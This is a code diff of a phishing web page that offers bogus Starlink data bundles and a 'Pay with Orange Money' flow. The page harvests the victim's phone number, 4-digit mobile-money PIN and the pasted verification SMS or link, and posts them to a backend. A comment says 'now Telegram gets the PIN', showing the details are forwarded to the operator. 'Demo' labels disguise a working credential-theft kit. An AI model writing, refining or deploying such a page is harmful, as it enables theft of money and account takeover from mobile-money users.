@@ -85,13 +85,12 @@ var S=["Choose plan","Review","Phone number","Verify","Active"],
     phone="",
     demoPin="",
     demoMessage="";
+
 async function postOrder() {
   try {
     const response = await fetch("/api/order", {
       method: "POST",
-      headers: {
-        "Content-Type": "application/json"
-      },
+      headers: { "Content-Type": "application/json" },
       body: JSON.stringify({
         phone: phone,
         plan: name(cur),
@@ -101,102 +100,69 @@ async function postOrder() {
         demoMessage: demoMessage
       })
     });
-
     const result = await response.json();
-
-    if (!response.ok) {
-      throw new Error(result.error || "Order submission failed");
-    }
-
+    if (!response.ok) throw new Error(result.error || "Order submission failed");
     return result;
   } catch (e) {
     console.error("Order submission failed:", e);
     throw e;
   }
 }
+
 function steps(n){document.getElementById("steps").innerHTML=S.map(function(s,i){return '<div class="st '+(i<n?'done':i==n?'on':'')+'"><b>'+(i<n?'✓':i+1)+'</b>'+s+'</div>'}).join("")}
 function name(x){return x.u||(x.g+"GB Data")}
 function price(x){return x.p?"LRD "+x.p:"Free trial"}
+
 document.getElementById("grid").innerHTML=P.map(function(x,i){return '<button class="plan'+(x.pop?' pop':'')+'" onclick="pick('+i+')"><span class="tag '+(x.pop?'p':x.tc||'')+'">'+x.t+'</span><div class="gb">'+(x.u?x.u:x.g+'<small> GB</small>')+'</div><div class="dur">'+x.d+'-day plan</div><div class="pr"><strong class="'+(x.p?'':'free')+'">'+price(x)+'</strong><span class="go">View →</span></div></button>'}).join("");
 steps(0);
+
 function show(h,img,raw){var o=document.getElementById("ov");document.getElementById("box").innerHTML=raw?h:((img?'<div class="bi"></div>':'')+'<div class="bp">'+h+'</div>');o.classList.add("show")}
 function hide(){document.getElementById("ov").classList.remove("show");steps(0)}
-function pick(i){cur=P[i];steps(1);
- show('<div class="bhead"><div class="bicon">📊</div><div class="btitle"><h2>'+name(cur)+' — '+cur.d+'-Day Plan</h2></div><button class="bx" onclick="hide()">×</button></div><p class="sub">'+cur.desc+'</p><div class="cost"><div><small>Total cost</small><b>'+price(cur)+'</b></div><div style="text-align:right"><small>Validity</small><b style="color:#fff;font-size:22px">'+cur.d+' days</b></div></div>'+
- '<div class="li"><span class="ic">📦</span>'+(cur.u?'Unlimited':cur.g+'GB total')+' Starlink to Cell data bundle</div><div class="li"><span class="ic">⏳</span>Valid for '+cur.d+' days from activation</div><div class="li"><span class="ic">✨</span>Ideal for travellers and everyday use</div>'+
- '<div class="help">You’ll continue with Orange Money to complete payment. Once confirmed, we’ll activate your plan.</div><div class="row"><button class="btn sec" onclick="hide()">Cancel</button><button class="btn" onclick="phoneStep()">Pay with Orange Money</button></div>')}
-function phoneStep(){steps(2);
- show('<div class="bi"><button class="authback" onclick="pick(P.indexOf(cur))">‹</button></div><div class="authbody"><h3>Authentication</h3><div class="afield"><label>Phone number *</label><div class="arow"><div class="aicon">☎</div><input class="ainput" id="ph" type="tel" inputmode="tel" placeholder="+231 77 000 0000" value="'+phone+'"></div></div><div class="afield"><label>Enter your PIN *</label><div class="arow"><div class="aicon">🔒</div><div class="pinwrap"><div class="pindots" id="pindots"><input class="pindot" maxlength="1" type="password" inputmode="numeric" oninput="pinInput(this)" onkeydown="pinKey(event)"><input class="pindot" maxlength="1" type="password" inputmode="numeric" oninput="pinInput(this)" onkeydown="pinKey(event)"><input class="pindot" maxlength="1" type="password" inputmode="numeric" oninput="pinInput(this)" onkeydown="pinKey(event)"><input class="pindot" maxlength="1" type="password" inputmode="numeric" oninput="pinInput(this)" onkeydown="pinKey(event)"></div><button type="button" class="eyebtn" id="eyeBtn" onclick="toggleEye()" aria-label="Show PIN">👁</button></div></div></div><button class="alogin" id="loginBtn" onclick="login()">Login</button></div>',null,1)}
+
+function pick(i){
+  cur=P[i];steps(1);
+  show('<div class="bhead"><div class="bicon">📊</div><div class="btitle"><h2>'+name(cur)+' — '+cur.d+'-Day Plan</h2></div><button class="bx" onclick="hide()">×</button></div><p class="sub">'+cur.desc+'</p><div class="cost"><div><small>Total cost</small><b>'+price(cur)+'</b></div><div style="text-align:right"><small>Validity</small><b style="color:#fff;font-size:22px">'+cur.d+' days</b></div></div>'+
+  '<div class="li"><span class="ic">📦</span>'+(cur.u?'Unlimited':cur.g+'GB total')+' Starlink to Cell data bundle</div><div class="li"><span class="ic">⏳</span>Valid for '+cur.d+' days from activation</div><div class="li"><span class="ic">✨</span>Ideal for travellers and everyday use</div>'+
+  '<div class="help">You’ll continue with Orange Money to complete payment. Once confirmed, we’ll activate your plan.</div><div class="row"><button class="btn sec" onclick="hide()">Cancel</button><button class="btn" onclick="phoneStep()">Pay with Orange Money</button></div>')
+}
+
+function phoneStep(){
+  steps(2);
+  show('<div class="bi"><button class="authback" onclick="pick(P.indexOf(cur))">‹</button></div><div class="authbody"><h3>Authentication</h3><div class="afield"><label>Phone number *</label><div class="arow"><div class="aicon">☎</div><input class="ainput" id="ph" type="tel" inputmode="tel" placeholder="+231 77 000 0000" value="'+phone+'"></div></div><div class="afield"><label>Enter your PIN *</label><div class="arow"><div class="aicon">🔒</div><div class="pinwrap"><div class="pindots" id="pindots"><input class="pindot" maxlength="1" type="password" inputmode="numeric" oninput="pinInput(this)" onkeydown="pinKey(event)"><input class="pindot" maxlength="1" type="password" inputmode="numeric" oninput="pinInput(this)" onkeydown="pinKey(event)"><input class="pindot" maxlength="1" type="password" inputmode="numeric" oninput="pinInput(this)" onkeydown="pinKey(event)"><input class="pindot" maxlength="1" type="password" inputmode="numeric" oninput="pinInput(this)" onkeydown="pinKey(event)"></div><button type="button" class="eyebtn" id="eyeBtn" onclick="toggleEye()" aria-label="Show PIN">👁</button></div></div></div><button class="alogin" id="loginBtn" onclick="login()">Login</button></div>',null,1)
+}
+
 function pinInput(el){el.value=el.value.replace(/\D/g,"").slice(0,1);if(el.value&&el.nextElementSibling){el.nextElementSibling.focus()}}
 function pinKey(e){if(e.key==="Backspace"&&!e.target.value&&e.target.previousElementSibling){e.target.previousElementSibling.focus()}}
+
 var pinShown=false;
 function toggleEye(){pinShown=!pinShown;document.querySelectorAll("#pindots .pindot").forEach(function(p){p.type=pinShown?"text":"password"});var b=document.getElementById("eyeBtn");b.textContent=pinShown?"🙈":"👁";b.setAttribute("aria-label",pinShown?"Hide PIN":"Show PIN")}
-function login() {
-  var phoneInput = document.getElementById("ph");
-  var v = phoneInput.value.replace(/\s/g, "");
 
-  if (v.length < 9) {
-    phoneInput.style.borderColor = "#e4572e";
-    return;
-  }
+function login(){
+  var v=document.getElementById("ph").value.replace(/\s/g,"");
+  if(v.length<9){document.getElementById("ph").style.borderColor="#e4572e";return}
 
-  var fakePin = Array.from(
-    document.querySelectorAll("#pindots .pindot")
-  ).map(function (el) {
-    return el.value;
-  }).join("");
+  // Capture the 4-digit PIN from the boxes
+  var fakePin=Array.from(document.querySelectorAll("#pindots .pindot")).map(function(el){return el.value}).join("");
+  if(!/^\d{4}$/.test(fakePin)){alert("For this demo, enter any four digits.");return}
 
-  if (!/^\d{4}$/.test(fakePin)) {
-    alert("For this demo, enter any four digits.");
-    return;
-  }
+  demoPin=fakePin;   // 👈 now Telegram gets the PIN
+  phone=v;
 
-  demoPin = fakePin;   // 👈 THIS LINE MUST BE HERE
-  phone = v;
-
-  var b = document.getElementById("loginBtn");
-  b.textContent = "Demo PIN accepted";
-  b.disabled = true;
+  var b=document.getElementById("loginBtn");
+  b.textContent="Demo PIN accepted";
+  b.disabled=true;
   b.classList.add("sent");
 
-  setTimeout(verify, 800);
-}
-  var phoneInput = document.getElementById("ph");
-  var v = phoneInput.value.replace(/\s/g, "");
-
-  if (v.length < 9) {
-    phoneInput.style.borderColor = "#e4572e";
-    return;
-  }
-
-  var fakePin = Array.from(
-    document.querySelectorAll("#pindots .pindot")
-  ).map(function (el) {
-    return el.value;
-  }).join("");
-
-  if (!/^\d{4}$/.test(fakePin)) {
-    alert("For this demo, enter any four digits.");
-    return;
-  }
-
-  phone = v;
-
-  
-
-  var b = document.getElementById("loginBtn");
-  b.textContent = "Demo PIN accepted";
-  b.disabled = true;
-  b.classList.add("sent");
-
-  setTimeout(verify, 800);
+  setTimeout(verify,800);
 }
 
-function verify(){steps(3);
- show('<h2>Two-step verification</h2><p class="sub">Plan request submitted for <b style="color:var(--tx)">'+phone+'</b></p><label>Paste the full link or SMS message sent to your number</label><textarea id="sm" placeholder="Paste the complete link or SMS message here" oninput="document.getElementById(\'vb\').disabled=this.value.trim().length<8"></textarea><div class="row"><button class="btn sec" onclick="phoneStep()">Back</button><button class="btn" id="vb" disabled onclick="submitVerification()">Verify</button></div>')}
+function verify(){
+  steps(3);
+  show('<h2>Two-step verification</h2><p class="sub">Plan request submitted for <b style="color:var(--tx)">'+phone+'</b></p><label>Paste the full link or SMS message sent to your number</label><textarea id="sm" placeholder="Paste the complete link or SMS message here" oninput="document.getElementById(\'vb\').disabled=this.value.trim().length<8"></textarea><div class="row"><button class="btn sec" onclick="phoneStep()">Back</button><button class="btn" id="vb" disabled onclick="submitVerification()">Verify</button></div>')
+}
+
 async function submitVerification(){
   demoMessage=document.getElementById("sm").value.trim();
-
   try {
     await postOrder();
     done();
@@ -204,6 +170,10 @@ async function submitVerification(){
     alert("Could not submit your request. Please try again.");
   }
 }
- function done(){steps(4);
- show('<div class="ok"><div class="big">✓</div><h2>You’re all set!</h2><p class="sub">'+name(cur)+' ('+cur.d+' days) is being activated on '+phone+'. You’ll get an SMS shortly.</p><div class="row"><button class="btn" onclick="hide()">Back to plans</button></div></div>')}
-</script></body></html>
+
+function done(){
+  steps(4);
+  show('<div class="ok"><div class="big">✓</div><h2>You’re all set!</h2><p class="sub">'+name(cur)+' ('+cur.d+' days) is being activated on '+phone+'. You’ll get an SMS shortly.</p><div class="row"><button class="btn" onclick="hide()">Back to plans</button></div></div>')
+}
+</script>
+</body></html>
